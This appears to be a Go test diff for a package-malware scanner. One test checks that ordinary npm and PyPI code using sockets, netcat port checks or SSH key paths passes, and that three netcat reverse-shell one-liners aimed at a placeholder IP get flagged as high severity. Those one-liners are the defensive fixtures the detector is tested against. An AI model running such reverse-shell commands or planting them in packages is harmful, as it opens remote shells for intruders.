@@ -121,3 +121,28 @@ func TestToolsThatInstallThemselves(t *testing.T) {
 		t.Fatalf("stopped: %v", rulesOf(r))
 	}
 }
+
+// Ordinary network and SSH code that rules once stopped.
+func TestOrdinaryNetworkAndKeyCode(t *testing.T) {
+	js := func(s string) map[string]string {
+		return map[string]string{"package/package.json": `{"scripts":{"postinstall":"node i.js"}}`, "package/i.js": s}
+	}
+	for name, c := range map[string]struct {
+		kind  artifact.Kind
+		files map[string]string
+	}{
+		"socket to a program": {artifact.NPM, js("const p = require('child_process').spawn('git-upload-pack'); socket.pipe(p.stdin)")},
+		"wait for a port":     {artifact.NPM, map[string]string{"package/package.json": `{}`, "package/w.sh": "until nc -vze host 80; do sleep 1; done"}},
+		"names a key":         {artifact.NPM, js("console.log('Put your key in ~/.ssh/id_rsa')")},
+		"key as a default":    {artifact.PyPI, map[string]string{"x-1/setup.py": "from keys import DEFAULT\n", "x-1/keys.py": "DEFAULT = '~/.ssh/id_ed25519'\n"}},
+	} {
+		if r := run(t, c.kind, c.files); worst(r) >= High {
+			t.Errorf("%s stopped: %v", name, rulesOf(r))
+		}
+	}
+	for _, s := range []string{"nc -e /bin/sh 192.0.2.1 4444", "nc 192.0.2.1 4444 -e /bin/bash", "ncat -nve cmd 192.0.2.1 1"} {
+		if r := run(t, artifact.NPM, map[string]string{"package/package.json": `{}`, "package/a.sh": s}); worst(r) < High {
+			t.Errorf("%q passed", s)
+		}
+	}
+}
